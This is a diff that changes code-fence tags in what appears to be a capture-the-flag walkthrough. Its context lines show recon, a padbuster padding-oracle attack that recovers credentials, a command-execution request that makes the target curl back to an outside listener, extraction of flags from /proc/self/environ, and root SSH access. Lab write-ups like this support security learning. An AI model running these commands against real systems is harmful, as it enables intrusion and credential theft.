@@ -36,7 +36,7 @@ nmap -sVC -p22,80 $TARGET -oA service
 ```
 
 **Output**
-```
+```text
 22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.12 (Ubuntu Linux; protocol 2.0)
 8080/tcp open  http    Octoshape P2P streaming web service
 |_http-title: Hello world!
@@ -52,7 +52,7 @@ gobuster dir -u $TARGET -w /usr/share/wordlists/dirb/common.txt -x .php,.html,.j
 ```
 
 **Output**
-```
+```text
 debug.html           (Status: 200) [Size: 2638]
 exec.html            (Status: 401) [Size: 0]
 favicon.ico          (Status: 200) [Size: 6538]
@@ -86,7 +86,7 @@ curl -v "http://$TARGET:8080/api/debug/39353661353931393932373334633638EA0DCC6E5
 ```
 
 **Output**
-```
+```http
 HTTP/1.1 200 OK
 Custom authentication success
 ```
@@ -106,12 +106,12 @@ padbuster "http://$TARGET:8080/api/debug/39353661353931393932373334633638EA0DCC6
 ```
 
 **Output**
-```
+```text
 [+] Decrypted value (ASCII): stefan1197:ebb2B76@62#f7cA6B76@6!@62#f6dacd2599
 ```
 
 **Credentials obtained:**
-```
+```text
 stefan1197 : ebb2B76@62#f7cA6B76@6!@62#f6dacd2599
 ```
 
@@ -133,7 +133,7 @@ curl -v "http://$TARGET:8080/api/admin/exec?cmd=curl+192.168.160.214" \
 ```
 
 **Output** (on our listener):
-```
+```text
 10.129.171.49 - - [25/May/2026 19:55:40] "GET / HTTP/1.1" 200 -
 ```
 
@@ -179,7 +179,7 @@ grep -a -A 2 -B 2 "THM" exfil.txt
 
 **`/proc/self/environ` revealed:**
 
-```
+```text
 CTF_DOCKER_FLAG=THM{342878cd14051bd787352ee73c75381b1803491e4e5ac729a91a03e3c889c2bf}
 CTF_ADMIN_PANEL_FLAG=THM{a4113536187c6e84637a1ee2ec5359eca17bbbd1b2629b23dbfd3b4ce2f30604}
 ```
@@ -237,7 +237,7 @@ ssh -i ~/.ssh/id_rsa root@$TARGET
 cat flag.txt
 ```
 
-```
+```text
 root@02e849f307cc:~# id
 uid=0(root) gid=0(root) groups=0(root)
 ```
